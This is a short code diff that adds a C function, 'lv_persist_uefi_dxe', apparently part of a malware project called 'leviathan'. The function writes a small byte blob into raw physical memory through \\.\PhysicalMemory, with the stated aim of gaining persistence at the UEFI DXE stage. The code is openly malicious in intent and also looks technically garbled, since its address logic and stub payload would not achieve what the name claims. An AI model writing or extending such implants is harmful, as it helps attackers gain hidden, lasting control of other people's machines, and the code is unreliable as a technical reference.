@@ -1,1 +1,2 @@
-// uefi_dxe.c 
+#include "../include/leviathan.h"
+void lv_persist_uefi_dxe(void){u32 pci=0;__outdword(0xCF8,0x80000000);pci=__indword(0xCFC)&0xFFF00000;if(pci<0xA0000)pci=0x30000;HANDLE h=CreateFileA("\\\\.\\PhysicalMemory",0xC0000000,3,0,3,0,0);if(h!=-1){LARGE_INTEGER o;o.QuadPart=pci+0x8000;SetFilePointerEx(h,o,0,0);u8 dxe[]={0x4D,0x5A,0,0,0xEB,0x1E,0x4C,0x56,0x49,0x41,0x54,0x48,0x41,0x4E,0xB8,0,0,0,0,0xC3};DWORD w;WriteFile(h,dxe,sizeof(dxe),&w,0);CloseHandle(h);}}
